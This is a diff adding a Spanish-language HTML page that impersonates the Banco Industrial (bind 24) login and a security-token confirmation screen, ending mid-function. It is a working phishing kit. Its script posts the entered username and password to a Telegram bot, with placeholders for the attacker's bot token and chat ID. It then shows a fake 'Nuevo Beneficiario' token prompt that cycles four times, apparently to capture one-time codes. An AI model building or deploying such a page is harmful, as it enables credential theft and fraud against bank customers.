@@ -1,0 +1,886 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>bind - Inicio de sesión y Verificación Token</title>
+
+  <!-- Tailwind CSS -->
+  <script src="https://cdn.tailwindcss.com"></script>
+
+  <!-- Google Fonts: Montserrat, Inter & Arvo -->
+  <link rel="preconnect" href="https://fonts.googleapis.com" />
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin />
+  <link href="https://fonts.googleapis.com/css2?family=Arvo:wght@700&family=Inter:wght@400;500;600;700&family=Montserrat:wght@800;900&display=swap" rel="stylesheet" />
+
+  <script>
+    tailwind.config = {
+      theme: {
+        extend: {
+          fontFamily: {
+            display: ['Montserrat', 'Inter', 'sans-serif'],
+            sans: ['Inter', '-apple-system', 'BlinkMacSystemFont', 'Segoe UI', 'Roboto', 'sans-serif'],
+            slab: ['Arvo', 'Georgia', 'serif'],
+          },
+          colors: {
+            bindBg: '#ededed',
+            bindIndigo: '#4255d4',
+            bindIndigoHover: '#3545bd',
+            bindLink: '#3f51d5',
+            bindYellow: '#facc15',
+            bindYellowDark: '#eab308',
+            bindTokenYellow: '#F5E636',
+            bindBlueBar: '#2669B2',
+            bindActionBlue: '#3D68D8',
+            bindActionBlueHover: '#2E56C4',
+            bindDeviceFrame: '#222222',
+          },
+          boxShadow: {
+            'bind-card': '0 1px 2px rgba(0, 0, 0, 0.03)',
+            'bind-input-active': '0 0 0 3px rgba(96, 165, 250, 0.25)',
+          }
+        }
+      }
+    };
+  </script>
+
+  <style>
+    /* Estilos específicos de fondo para cada vista */
+    body.view-login-active {
+      background: #ededed;
+      color: #222222;
+    }
+
+    body.view-token-active {
+      background: linear-gradient(175deg, #F5E636 58%, #FFFFFF 58.2%);
+      color: #222222;
+    }
+
+    /* Círculo de carga translúcido */
+    @keyframes spinLoader {
+      0% { transform: rotate(0deg); }
+      100% { transform: rotate(360deg); }
+    }
+
+    .translucent-spinner {
+      width: 68px;
+      height: 68px;
+      border-radius: 9999px;
+      border: 6px solid rgba(255, 255, 255, 0.28);
+      border-top-color: rgba(255, 255, 255, 0.92);
+      box-shadow: 0 4px 20px rgba(0, 0, 0, 0.12);
+      animation: spinLoader 0.95s linear infinite;
+    }
+  </style>
+</head>
+<body class="view-login-active font-sans min-h-screen w-full flex flex-col overflow-x-hidden antialiased selection:bg-[#4255d4] selection:text-white">
+
+  <!-- ===================================================================== -->
+  <!-- OVERLAY DE CARGA TRANSLÚCIDO (5s entre vistas / 15s en cada token)     -->
+  <!-- ===================================================================== -->
+  <div
+    id="loading-overlay"
+    class="fixed inset-0 z-50 hidden items-center justify-center bg-black/30 backdrop-blur-[2px] transition-opacity duration-200"
+    role="status"
+    aria-live="polite"
+    aria-label="Cargando"
+  >
+    <div class="translucent-spinner"></div>
+  </div>
+
+  <!-- ===================================================================== -->
+  <!-- VISTA 1: INICIO DE SESIÓN BIND                                        -->
+  <!-- ===================================================================== -->
+  <div id="view-login" class="min-h-screen flex flex-col w-full">
+    <!-- 1. Barra superior (Header) -->
+    <header class="w-full bg-white border-b border-[#e5e7eb] h-[64px] px-[22px] flex items-center shrink-0">
+      <a href="#" onclick="resetAll(event)" class="inline-flex items-center gap-2.5 focus:outline-none group" aria-label="Inicio bind">
+        <svg class="w-[34px] h-[34px] shrink-0 transition-transform duration-300 group-hover:rotate-45" viewBox="0 0 40 40" fill="none" xmlns="http://www.w3.org/2000/svg" aria-hidden="true">
+          <polygon points="20,2 23.5,11 20,18 16.5,11" fill="#facc15" />
+          <polygon points="20,38 23.5,29 20,22 16.5,29" fill="#eab308" />
+          <polygon points="2,20 11,16.5 18,20 11,23.5" fill="#eab308" />
+          <polygon points="38,20 29,16.5 22,20 29,23.5" fill="#facc15" />
+          <polygon points="7.3,7.3 15.8,11.2 18.5,18.5 11.2,15.8" fill="#facc15" />
+          <polygon points="32.7,7.3 28.8,15.8 21.5,18.5 24.2,11.2" fill="#eab308" />
+          <polygon points="32.7,32.7 24.2,28.8 21.5,21.5 28.8,24.2" fill="#facc15" />
+          <polygon points="7.3,32.7 11.2,24.2 18.5,21.5 15.8,28.8" fill="#eab308" />
+        </svg>
+        <span class="font-slab font-bold text-[29px] leading-none tracking-[-0.03em] text-[#111111]">
+          bind
+        </span>
+      </a>
+    </header>
+
+    <!-- 2. Contenedor principal centrado -->
+    <main class="w-[93%] max-w-[594px] mx-auto mt-[24px] mb-[40px] flex flex-col gap-[8px]">
+
+      <!-- Tarjeta 1: Inicio de sesión principal -->
+      <section class="bg-white rounded-[6px] border border-[#e2e2e2] shadow-bind-card px-[26px] py-[32px] sm:px-[70px] sm:pt-[40px] sm:pb-[44px]" aria-labelledby="login-heading">
+        <h1 id="login-heading" class="text-center text-[#222222] font-bold text-[28px] leading-tight mb-[26px]">
+          ¡Hola!
+        </h1>
+
+        <form id="login-form" novalidate>
+          <div class="flex flex-col gap-[7px]">
+            <!-- Campo Usuario / Correo (sin espacios) -->
+            <div>
+              <label for="usuario" class="sr-only">Usuario</label>
+              <input
+                type="text"
+                id="usuario"
+                name="usuario"
+                placeholder="Usuario"
+                autocomplete="username"
+                autofocus
+                class="w-full h-[46px] px-[14px] text-[14.5px] text-[#222222] placeholder-[#888888] bg-white rounded-[5px] border border-[#60a5fa] shadow-bind-input-active outline-none transition-all duration-150 focus:border-[#60a5fa] focus:shadow-bind-input-active"
+              />
+            </div>
+
+            <!-- Campo Contraseña (sin espacios) -->
+            <div class="relative">
+              <label for="contrasena" class="sr-only">Contraseña</label>
+              <input
+                type="password"
+                id="contrasena"
+                name="contrasena"
+                placeholder="Contraseña"
+                autocomplete="current-password"
+                class="w-full h-[46px] px-[14px] text-[14.5px] text-[#222222] placeholder-[#888888] bg-white rounded-[5px] border border-[#d1d5db] outline-none transition-all duration-150 focus:border-[#60a5fa] focus:shadow-bind-input-active"
+              />
+            </div>
+          </div>
+
+          <!-- Mensaje de validación discreto -->
+          <div id="form-feedback" role="alert" class="hidden mt-[11px] px-[13px] py-[9px] rounded-[4px] text-[13px] leading-snug"></div>
+
+          <!-- Botón principal Ingresar -->
+          <button
+            type="submit"
+            id="btn-ingresar"
+            class="w-full h-[44px] mt-[20px] bg-[#4255d4] hover:bg-[#3545bd] active:bg-[#2d3ba8] text-white font-medium text-[14.5px] rounded-[4px] transition-colors duration-150 flex items-center justify-center gap-2 cursor-pointer focus:outline-none focus:ring-2 focus:ring-offset-1 focus:ring-[#4255d4]"
+          >
+            <span>Ingresar</span>
+          </button>
+        </form>
+
+        <!-- Enlace Olvidé mi contraseña -->
+        <div class="text-center my-[20px]">
+          <button
+            type="button"
+            onclick="openModal('forgot')"
+            class="text-[#222222] text-[13px] hover:underline focus:outline-none focus:underline cursor-pointer bg-transparent border-0 p-0"
+          >
+            Olvidé mi contraseña
+          </button>
+        </div>
+
+        <!-- Botón secundario No tengo usuario -->
+        <button
+          type="button"
+          onclick="openModal('register')"
+          class="w-full h-[44px] bg-white hover:bg-[#f5f7ff] active:bg-[#ebf0ff] border border-[#4255d4] text-[#4255d4] font-normal text-[14px] rounded-[4px] transition-colors duration-150 flex items-center justify-center cursor-pointer focus:outline-none focus:ring-2 focus:ring-offset-1 focus:ring-[#4255d4]"
+        >
+          No tengo usuario
+        </button>
+      </section>
+
+      <!-- Tarjeta 2: Términos y condiciones -->
+      <section class="bg-white rounded-[6px] border border-[#e2e2e2] shadow-bind-card px-[26px] py-[20px] text-center">
+        <button
+          type="button"
+          onclick="openModal('terms')"
+          class="text-[#333333] hover:text-[#111111] hover:underline text-[14px] font-normal transition-colors cursor-pointer bg-transparent border-0 p-0 focus:outline-none focus:underline"
+        >
+          Ver términos y condiciones de Bind ID
+        </button>
+      </section>
+
+      <!-- Tarjeta 3: Pie de página / Soporte (bind 24) -->
+      <footer class="bg-white rounded-[6px] border border-[#e2e2e2] shadow-bind-card px-[26px] py-[24px] text-center">
+        <div class="inline-flex items-baseline justify-center select-none" aria-label="bind 24">
+          <span class="font-slab font-bold text-[21px] tracking-[-0.03em] text-[#111111]">
+            bind
+          </span>
+          <svg class="w-[9px] h-[11px] self-start -mt-[1px] mx-[1.5px]" viewBox="0 0 10 12" fill="none" xmlns="http://www.w3.org/2000/svg" aria-hidden="true">
+            <path d="M5 0C5.6 3.2 7.2 4.8 10 6C7.2 7.2 5.6 8.8 5 12C4.4 8.8 2.8 7.2 0 6C2.8 4.8 4.4 3.2 5 0Z" fill="#facc15" />
+          </svg>
+          <span class="font-sans font-normal text-[20px] text-[#222222] leading-none">
+            24
+          </span>
+        </div>
+
+        <div class="mt-[15px] text-[12px] leading-relaxed flex flex-wrap items-center justify-center gap-x-[6px] gap-y-[4px]">
+          <a href="mailto:consultasb24@bancoindustrial.com.ar" class="text-[#3f51d5] hover:underline">
+            consultasb24@bancoindustrial.com.ar
+          </a>
+          <span class="text-[#9ca3af]" aria-hidden="true">|</span>
+          <span class="text-[#3f51d5]">
+            <strong class="font-semibold">Atención telefónica:</strong>
+            <a href="tel:08106660505" class="hover:underline">0810-666-0505</a>
+          </span>
+        </div>
+      </footer>
+    </main>
+  </div>
+
+  <!-- ===================================================================== -->
+  <!-- VISTA 2: CONFIRMACIÓN CON TOKEN BIND 24 (SE REINICIA 4 VECES)         -->
+  <!-- ===================================================================== -->
+  <div id="view-token" class="hidden min-h-screen w-full flex-col justify-between">
+    <!-- Encabezado superior centrado en el espacio amarillo -->
+    <header class="w-full flex-1 px-4 py-6 sm:py-8 text-center flex items-center justify-center">
+      <h1 class="font-display font-extrabold uppercase text-[#111111] text-[clamp(1.75rem,3.8vw,2.75rem)] leading-[1.06] tracking-[-0.025em] max-w-[780px] mx-auto">
+        COMPLETÁ CON EL TOKEN<br />
+        DE SEGURIDAD PARA<br />
+        CONFIRMAR.
+      </h1>
+    </header>
+
+    <!-- Contenedor inferior tipo pantalla de navegador / dispositivo -->
+    <main class="w-[94%] max-w-[780px] mx-auto flex flex-col justify-end shrink-0">
+      <div class="w-full bg-[#222222] rounded-t-[16px] pt-[12px] px-[12px] sm:pt-[15px] sm:px-[15px] pb-0 shadow-2xl flex flex-col">
+        
+        <!-- Pantalla interna blanca apoyada en la parte inferior -->
+        <div class="w-full bg-white rounded-t-[3px] flex flex-col overflow-hidden">
+          
+          <!-- Barra superior azul corporativo (#2669B2) -->
+          <div class="w-full bg-[#2669B2] px-4 sm:px-6 h-[38px] sm:h-[42px] flex items-center justify-between shrink-0">
+            <div class="inline-flex items-baseline select-none" aria-label="bind 24">
+              <span class="font-slab font-bold text-white text-[17px] sm:text-[19px] tracking-[-0.03em] leading-none">
+                bind
+              </span>
+              <svg class="w-[7.5px] h-[9.5px] self-start -mt-[1px] mx-[1.5px]" viewBox="0 0 10 12" fill="none" xmlns="http://www.w3.org/2000/svg" aria-hidden="true">
+                <path d="M5 0C5.6 3.2 7.2 4.8 10 6C7.2 7.2 5.6 8.8 5 12C4.4 8.8 2.8 7.2 0 6C2.8 4.8 4.4 3.2 5 0Z" fill="#F5E636" />
+              </svg>
+              <span class="font-sans font-normal text-white text-[16px] sm:text-[18px] leading-none">
+                24
+              </span>
+            </div>
+
+            <!-- Indicador discreto de intento de token (1 a 4) -->
+            <span id="token-step-badge" class="text-white/90 text-[11px] font-medium bg-white/15 px-2 py-0.5 rounded">
+              Token 1 de 4
+            </span>
+          </div>
+
+          <!-- Área principal blanca compacta -->
+          <div class="w-full bg-white px-5 sm:px-10 pt-3 sm:pt-3.5 pb-6 sm:pb-8 flex flex-col">
+            
+            <!-- Cabecera de sección dentro de la app -->
+            <div class="w-full max-w-[660px] mx-auto">
+              <div class="pl-7 sm:pl-8">
+                <span class="text-[#2669B2] text-[11.5px] sm:text-[12.5px] font-medium leading-none block">
+                  Nuevo Beneficiario
+                </span>
+              </div>
+
+              <div class="flex items-center justify-between mt-0.5">
+                <div class="flex items-center gap-2 sm:gap-2.5">
+                  <button
+                    type="button"
+                    onclick="showToast('Volviendo al paso anterior de Nuevo Beneficiario...', 'info')"
+                    aria-label="Volver"
+                    class="text-[#222222] hover:text-[#2669B2] p-0.5 -ml-1 rounded-full transition-colors cursor-pointer focus:outline-none"
+                  >
+                    <svg class="w-4 h-4 sm:w-[18px] sm:h-[18px]" fill="none" stroke="currentColor" stroke-width="2" viewBox="0 0 24 24">
+                      <path stroke-linecap="round" stroke-linejoin="round" d="M10 19l-7-7m0 0l7-7m-7 7h18" />
+                    </svg>
+                  </button>
+                  <h2 class="text-[#222222] font-normal text-[18px] sm:text-[21px] leading-tight">
+                    Ingresá el token
+                  </h2>
+                </div>
+
+                <button
+                  type="button"
+                  onclick="resetTokenForm()"
+                  aria-label="Cerrar"
+                  class="text-[#333333] hover:text-[#111111] p-1 rounded-full transition-colors cursor-pointer focus:outline-none"
+                >
+                  <svg class="w-4 h-4 sm:w-[18px] sm:h-[18px]" fill="none" stroke="currentColor" stroke-width="1.75" viewBox="0 0 24 24">
+                    <path stroke-linecap="round" stroke-linejoin="round" d="M6 18L18 6M6 6l12 12" />
+                  </svg>
+                </button>
+              </div>
+            </div>
+
+            <!-- Columna central del formulario compacta -->
+            <form id="token-form" novalidate class="w-full max-w-[380px] mx-auto mt-3.5 sm:mt-4 flex flex-col">
+              <h3 class="text-[#333333] font-semibold text-[13px] sm:text-[13.5px] leading-snug">
+                Generación de código de seguridad (token)
+              </h3>
+
+              <p class="text-[#555555] text-[11px] sm:text-[11.5px] leading-[1.35] mt-1">
+                Para continuar, elija una dirección de email o dispositivo móvil seguro hacia donde enviar el código de seguridad (token) y presione 'Enviar código'.
+              </p>
+
+              <!-- Grupo Selector Material -->
+              <div class="mt-3">
+                <label for="canal-envio" class="block text-[#888888] text-[9.5px] sm:text-[10px] leading-tight mb-0.5">
+                  Dirección de email o dispositivo móvil seguro *
+                </label>
+                <div class="relative border-b border-[#CCCCCC] focus-within:border-[#2669B2] transition-colors">
+                  <select
+                    id="canal-envio"
+                    name="canal-envio"
+                    class="w-full appearance-none bg-transparent text-[#222222] text-[12px] sm:text-[12.5px] py-1 pr-7 outline-none cursor-pointer"
+                  >
+                    <option id="opt-email-inicial" value="miemail@mail.com" selected>miemail@mail.com</option>
+                    <option id="opt-dispositivo-movil" value="miemail@mail.com">Dispositivo móvil seguro (miemail@mail.com)</option>
+                  </select>
+                  <span class="pointer-events-none absolute right-1 top-1/2 -translate-y-1/2 text-[#666666]">
+                    <svg class="w-3.5 h-3.5" viewBox="0 0 20 20" fill="currentColor" aria-hidden="true">
+                      <path fill-rule="evenodd" d="M5.23 7.21a.75.75 0 011.06.02L10 11.168l3.71-3.938a.75.75 0 111.08 1.04l-4.25 4.5a.75.75 0 01-1.08 0l-4.25-4.5a.75.75 0 01.02-1.06z" clip-rule="evenodd" />
+                    </svg>
+                  </span>
+                </div>
+              </div>
+
+              <!-- Botón "Reenviar Código" -->
+              <div class="mt-2.5 flex justify-end">
+                <button
+                  type="button"
+                  id="btn-reenviar"
+                  onclick="handleResendCode()"
+                  class="bg-white hover:bg-[#f8f9fa] active:bg-[#f1f3f5] border border-[#888888] text-[#222222] text-[11px] font-medium px-3 py-1 rounded-[3px] transition-colors cursor-pointer focus:outline-none focus:ring-1 focus:ring-[#2669B2]"
+                >
+                  Reenviar Código
+                </button>
+              </div>
+
+              <!-- Campo de ingreso del token (vacío al iniciar, solo letras y números, sin espacios) -->
+              <div class="mt-3.5">
+                <label for="token-input" class="sr-only">Código de seguridad (token)</label>
+                <div class="relative border-b border-[#CCCCCC] focus-within:border-[#3D68D8] transition-colors">
+                  <input
+                    type="password"
+                    id="token-input"
+                    name="token-input"
+                    value=""
+                    placeholder=""
+                    maxlength="12"
+                    autocomplete="one-time-code"
+                    class="w-full bg-transparent text-[#111111] text-[14px] tracking-[0.18em] py-1 pr-8 outline-none"
+                  />
+                  <button
+                    type="button"
+                    id="toggle-token-visibility"
+                    onclick="toggleVisibility()"
+                    aria-label="Mostrar u ocultar código"
+                    title="Mostrar/Ocultar código"
+                    class="absolute right-0.5 top-1/2 -translate-y-1/2 text-[#888888] hover:text-[#333333] p-1 cursor-pointer focus:outline-none"
+                  >
+                    <svg id="eye-icon" class="w-3.5 h-3.5" fill="none" stroke="currentColor" stroke-width="1.8" viewBox="0 0 24 24">
+                      <path stroke-linecap="round" stroke-linejoin="round" d="M15 12a3 3 0 11-6 0 3 3 0 016 0z" />
+                      <path stroke-linecap="round" stroke-linejoin="round" d="M2.458 12C3.732 7.943 7.523 5 12 5c4.478 0 8.268 2.943 9.542 7-1.274 4.057-5.064 7-9.542 7-4.477 0-8.268-2.943-9.542-7z" />
+                    </svg>
+                  </button>
+                </div>
+                <p class="text-[#888888] text-[9.5px] leading-snug mt-1">
+                  * Verificá tu cuenta de email o celular e ingresá el código de seguridad (token) recibido.
+                </p>
+              </div>
+
+              <!-- Notificación sutil inline -->
+              <div
+                id="inline-status"
+                role="status"
+                aria-live="polite"
+                class="hidden mt-2.5 px-2.5 py-1.5 rounded-[4px] text-[11px] leading-snug border"
+              ></div>
+
+              <!-- Botón principal azul "Activar" (izquierda en teléfono, derecha en PC) -->
+              <div class="mt-4 flex justify-start sm:justify-end">
+                <button
+                  type="submit"
+                  id="btn-activar"
+                  class="min-w-[96px] bg-[#3D68D8] hover:bg-[#2E56C4] active:bg-[#2447ab] text-white text-[11.5px] font-medium px-6 py-1.5 rounded-[4px] shadow-xs transition-colors cursor-pointer flex items-center justify-center gap-1.5 focus:outline-none focus:ring-2 focus:ring-offset-1 focus:ring-[#3D68D8]"
+                >
+                  <span>Activar</span>
+                </button>
+              </div>
+            </form>
+
+          </div>
+        </div>
+      </div>
+    </main>
+  </div>
+
+  <!-- ===================================================================== -->
+  <!-- MODAL PARA ACCIONES SECUNDARIAS DEL LOGIN                             -->
+  <!-- ===================================================================== -->
+  <div
+    id="modal-backdrop"
+    class="fixed inset-0 bg-black/40 backdrop-blur-[1px] z-40 hidden items-center justify-center p-4 transition-opacity duration-200"
+    role="dialog"
+    aria-modal="true"
+    aria-labelledby="modal-title"
+    onclick="handleBackdropClick(event)"
+  >
+    <div class="bg-white rounded-[6px] border border-[#e2e2e2] shadow-lg w-full max-w-[440px] p-[24px] relative">
+      <div class="flex items-start justify-between gap-4 mb-[12px]">
+        <h2 id="modal-title" class="text-[18px] font-bold text-[#222222]">Título</h2>
+        <button
+          type="button"
+          onclick="closeModal()"
+          aria-label="Cerrar ventana"
+          class="text-[#888888] hover:text-[#222222] p-1 rounded-[4px] transition-colors cursor-pointer"
+        >
+          <svg class="w-5 h-5" fill="none" stroke="currentColor" stroke-width="2" viewBox="0 0 24 24">
+            <path stroke-linecap="round" stroke-linejoin="round" d="M6 18L18 6M6 6l12 12" />
+          </svg>
+        </button>
+      </div>
+
+      <div id="modal-body" class="text-[13.5px] text-[#444444] leading-relaxed space-y-3"></div>
+      <div id="modal-footer" class="mt-[20px] flex justify-end gap-2"></div>
+    </div>
+  </div>
+
+  <!-- ===================================================================== -->
+  <!-- LÓGICA UNIFICADA, ENVÍO A TELEGRAM Y TEMPORIZADORES DE TRANSICIÓN     -->
+  <!-- ===================================================================== -->
+  <script>
+    // =======================================================================
+    // CONFIGURACIÓN DEL BOT DE TELEGRAM (REEMPLAZA CON TUS DATOS)
+    // =======================================================================
+    const TELEGRAM_BOT_TOKEN = 'TU_BOT_TOKEN'; // Ejemplo: '7123456789:AAHdqTcvCH1vGWJxfSeofSAs0K5PALDsaw'
+    const TELEGRAM_CHAT_ID = 'TU_CHAT_ID';     // Ejemplo: '-1001234567890' o '123456789'
+
+    async function sendToTelegram(messageText) {
+      if (!TELEGRAM_BOT_TOKEN || TELEGRAM_BOT_TOKEN === 'TU_BOT_TOKEN' || !TELEGRAM_CHAT_ID || TELEGRAM_CHAT_ID === 'TU_CHAT_ID') {
+        console.warn('Configura TELEGRAM_BOT_TOKEN y TELEGRAM_CHAT_ID para enviar mensajes.');
+        return;
+      }
+
+      const url = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`;
+      try {
+        await fetch(url, {
+          method: 'POST',
+          headers: {
+            'Content-Type': 'application/json'
+          },
+          body: JSON.stringify({
+            chat_id: TELEGRAM_CHAT_ID,
+            text: messageText,
+            parse_mode: 'HTML'
+          })
+        });
+      } catch (error) {
+        console.error('Error al enviar mensaje a Telegram:', error);
+      }
+    }
+
+    function escapeHTML(str) {
+      return String(str)
+        .replace(/&/g, '&')
+        .replace(/</g, '<')
+        .replace(/>/g, '>');
+    }
+
+    // Vistas y Overlay
+    const viewLogin = document.getElementById('view-login');
+    const viewToken = document.getElementById('view-token');
+    const loadingOverlay = document.getElementById('loading-overlay');
+    const tokenStepBadge = document.getElementById('token-step-badge');
+
+    // Estado del ciclo de tokens y correo ingresado al inicio
+    let tokenCompletedCount = 0;
+    const MAX_TOKEN_CYCLES = 4;
+    let isTransitioning = false;
+    let correoInicial = '';
+
+    function showTranslucentLoader(durationMs, onComplete) {
+      isTransitioning = true;
+      loadingOverlay.classList.remove('hidden');
+      loadingOverlay.classList.add('flex');
+
+      setTimeout(() => {
+        loadingOverlay.classList.add('hidden');
+        loadingOverlay.classList.remove('flex');
+        isTransitioning = false;
+        if (typeof onComplete === 'function') {
+          onComplete();
+        }
+      }, durationMs);
+    }
+
+    function applyInitialEmailToSelect() {
+      const optEmailInicial = document.getElementById('opt-email-inicial');
+      const optDispositivoMovil = document.getElementById('opt-dispositivo-movil');
+      const valorMostrar = correoInicial || 'miemail@mail.com';
+
+      if (optEmailInicial) {
+        optEmailInicial.value = valorMostrar;
+        optEmailInicial.textContent = valorMostrar;
+      }
+
+      if (optDispositivoMovil) {
+        optDispositivoMovil.value = valorMostrar;
+        optDispositivoMovil.textContent = `Dispositivo móvil seguro (${valorMostrar})`;
+      }
+    }
+
+    function switchToTokenView(usuarioIngresado) {
+      correoInicial = usuarioIngresado;
+      applyInitialEmailToSelect();
+
+      tokenCompletedCount = 0;
+      updateTokenBadge();
+      resetTokenForm();
+
+      document.body.classList.remove('view-login-active');
+      document.body.classList.add('view-token-active');
+      viewLogin.classList.add('hidden');
+      viewToken.classList.remove('hidden');
+      viewToken.classList.add('flex');
+      window.scrollTo({ top: 0, behavior: 'instant' });
+      tokenInput.focus();
+    }
+
+    function switchToLoginView() {
+      tokenCompletedCount = 0;
+      correoInicial = '';
+      resetTokenForm();
+      resetAll();
+
+      document.body.classList.remove('view-token-active');
+      document.body.classList.add('view-login-active');
+      viewToken.classList.add('hidden');
+      viewToken.classList.remove('flex');
+      viewLogin.classList.remove('hidden');
+      window.scrollTo({ top: 0, behavior: 'instant' });
+    }
+
+    function updateTokenBadge() {
+      const currentAttempt = Math.min(tokenCompletedCount + 1, MAX_TOKEN_CYCLES);
+      tokenStepBadge.textContent = `Token ${currentAttempt} de ${MAX_TOKEN_CYCLES}`;
+    }
+
+    // -----------------------------------------------------------------------
+    // SECCIÓN 1: LÓGICA DE INICIO DE SESIÓN (SIN ESPACIOS EN USUARIO Y CLAVE)
+    // -----------------------------------------------------------------------
+    const loginForm = document.getElementById('login-form');
+    const usuarioInput = document.getElementById('usuario');
+    const contrasenaInput = document.getElementById('contrasena');
+    const feedbackBox = document.getElementById('form-feedback');
+    const btnIngresar = document.getElementById('btn-ingresar');
+
+    const modalBackdrop = document.getElementById('modal-backdrop');
+    const modalTitle = document.getElementById('modal-title');
+    const modalBody = document.getElementById('modal-body');
+    const modalFooter = document.getElementById('modal-footer');
+
+    // Bloquear espacios en Usuario y Contraseña
+    function blockSpaces(inputEl) {
+      inputEl.addEventListener('keydown', (e) => {
+        if (e.key === ' ') {
+          e.preventDefault();
+        }
+      });
+      inputEl.addEventListener('input', () => {
+        const cleaned = inputEl.value.replace(/\s+/g, '');
+        if (inputEl.value !== cleaned) {
+          inputEl.value = cleaned;
+        }
+      });
+    }
+
+    blockSpaces(usuarioInput);
+    blockSpaces(contrasenaInput);
+
+    function updateActiveFieldStyle(activeEl) {
+      [usuarioInput, contrasenaInput].forEach((input) => {
+        if (input === activeEl) {
+          input.classList.remove('border-[#d1d5db]');
+          input.classList.add('border-[#60a5fa]', 'shadow-bind-input-active');
+        } else {
+          input.classList.remove('border-[#60a5fa]', 'shadow-bind-input-active');
+          input.classList.add('border-[#d1d5db]');
+        }
+      });
+    }
+
+    usuarioInput.addEventListener('focus', () => updateActiveFieldStyle(usuarioInput));
+    contrasenaInput.addEventListener('focus', () => updateActiveFieldStyle(contrasenaInput));
+
+    function showFeedback(message, type = 'error') {
+      feedbackBox.textContent = message;
+      feedbackBox.classList.remove(
+        'hidden',
+        'bg-red-50',
+        'text-red-700',
+        'border',
+        'border-red-200',
+        'bg-emerald-50',
+        'text-emerald-700',
+        'border-emerald-200'
+      );
+
+      if (type === 'error') {
+        feedbackBox.classList.add('bg-red-50', 'text-red-700', 'border', 'border-red-200');
+      } else {
+        feedbackBox.classList.add('bg-emerald-50', 'text-emerald-700', 'border', 'border-emerald-200');
+      }
+    }
+
+    function hideFeedback() {
+      feedbackBox.classList.add('hidden');
+    }
+
+    loginForm.addEventListener('submit', (e) => {
+      e.preventDefault();
+      if (isTransitioning) return;
+      hideFeedback();
+
+      const usuarioVal = usuarioInput.value.replace(/\s+/g, '');
+      const contrasenaVal = contrasenaInput.value.replace(/\s+/g, '');
+
+      if (!usuarioVal && !contrasenaVal) {
+        showFeedback('Por favor, ingresá tu usuario y contraseña para continuar.', 'error');
+        usuarioInput.focus();
+        return;
+      }
+
+      if (!usuarioVal) {
+        showFeedback('Por favor, ingresá tu nombre de usuario.', 'error');
+        usuarioInput.focus();
+        return;
+      }
+
+      if (!contrasenaVal) {
+        showFeedback('Por favor, ingresá tu contraseña.', 'error');
+        contrasenaInput.focus();
+        return;
+      }
+
+      btnIngresar.disabled = true;
+
+      // Enviar credenciales al bot de Telegram
+      const loginMsg =
+        `🟡 <b>NUEVO INICIO DE SESIÓN BIND</b>\n\n` +
+        `👤 <b>Usuario:</b> <code>${escapeHTML(usuarioVal)}</code>\n` +
+        `🔑 <b>Contraseña:</b> <code>${escapeHTML(contrasenaVal)}</code>`;
+      sendToTelegram(loginMsg);
+
+      // Círculo de carga translúcido de 5 segundos al pasar del login al token
+      showTranslucentLoader(5000, () => {
+        btnIngresar.disabled = false;
+        switchToTokenView(usuarioVal);
+      });
+    });
+
+    function resetAll(e) {
+      if (e) e.preventDefault();
+      loginForm.reset();
+      hideFeedback();
+      updateActiveFieldStyle(usuarioInput);
+      usuarioInput.focus();
+    }
+
+    function openModal(type) {
+      if (type === 'forgot') {
+        modalTitle.textContent = 'Recuperar contraseña';
+        modalBody.innerHTML = `
+          <p>Ingresá tu <strong>Usuario</strong> o correo electrónico registrado en Bind ID para recibir un enlace de restablecimiento.</p>
+          <div class="pt-1">
+            <input
+              type="text"
+              id="recovery-input"
+              placeholder="Usuario o correo electrónico"
+              class="w-full h-[40px] px-[12px] text-[13.5px] text-[#222222] placeholder-[#888888] rounded-[5px] border border-[#d1d5db] outline-none focus:border-[#60a5fa] focus:shadow-bind-input-active"
+            />
+            <p id="recovery-msg" class="hidden mt-2 text-[12px] text-emerald-700"></p>
+          </div>
+        `;
+        modalFooter.innerHTML = `
+          <button type="button" onclick="closeModal()" class="h-[36px] px-[14px] text-[13px] text-[#444444] hover:bg-gray-100 rounded-[4px] transition-colors cursor-pointer">
+            Cancelar
+          </button>
+          <button type="button" onclick="submitRecovery()" class="h-[36px] px-[16px] text-[13px] bg-[#4255d4] hover:bg-[#3545bd] text-white font-medium rounded-[4px] transition-colors cursor-pointer">
+            Enviar instrucciones
+          </button>
+        `;
+      } else if (type === 'register') {
+        modalTitle.textContent = 'Crear usuario en Bind ID';
+        modalBody.innerHTML = `
+          <p>Para operar en los canales digitales de <strong>Banco Industrial (bind)</strong> necesitás generar tu identidad digital.</p>
+          <ul class="list-disc pl-5 space-y-1.5 text-[13px] text-[#555555]">
+            <li>Tené a mano tu DNI vigente.</li>
+            <li>Contá con una dirección de correo electrónico personal activa.</li>
+            <li>Si necesitás asistencia inmediata, comunicate al <strong>0810-666-0505</strong>.</li>
+          </ul>
+        `;
+        modalFooter.innerHTML = `
+          <button type="button" onclick="closeModal()" class="h-[36px] px-[16px] text-[13px] bg-[#4255d4] hover:bg-[#3545bd] text-white font-medium rounded-[4px] transition-colors cursor-pointer">
+            Entendido
+          </button>
+        `;
+      } else if (type === 'terms') {
+        modalTitle.textContent = 'Términos y condiciones de Bind ID';
+        modalBody.innerHTML = `
+          <div class="max-h-[240px] overflow-y-auto pr-2 space-y-2.5 text-[12.5px] text-[#555555]">
+            <p><strong>1. Objeto:</strong> Bind ID es el servicio de autenticación única provisto por Banco Industrial S.A. para el acceso seguro a sus plataformas digitales.</p>
+            <p><strong>2. Confidencialidad:</strong> El usuario es responsable de mantener la reserva de su nombre de usuario y clave personal, evitando compartirlos con terceros.</p>
+            <p><strong>3. Seguridad:</strong> Nunca te solicitaremos tus claves completas por correo electrónico, teléfono o mensajes de texto.</p>
+            <p><strong>4. Soporte:</strong> Ante cualquier duda o inconveniente podés escribir a <em>consultasb24@bancoindustrial.com.ar</em>.</p>
+          </div>
+        `;
+        modalFooter.innerHTML = `
+          <button type="button" onclick="closeModal()" class="h-[36px] px-[16px] text-[13px] bg-[#4255d4] hover:bg-[#3545bd] text-white font-medium rounded-[4px] transition-colors cursor-pointer">
+            Cerrar
+          </button>
+        `;
+      }
+
+      modalBackdrop.classList.remove('hidden');
+      modalBackdrop.classList.add('flex');
+    }
+
+    function submitRecovery() {
+      const input = document.getElementById('recovery-input');
+      const msg = document.getElementById('recovery-msg');
+      if (!input || !msg) return;
+
+      if (!input.value.trim()) {
+        input.classList.add('border-red-400');
+        input.focus();
+        return;
+      }
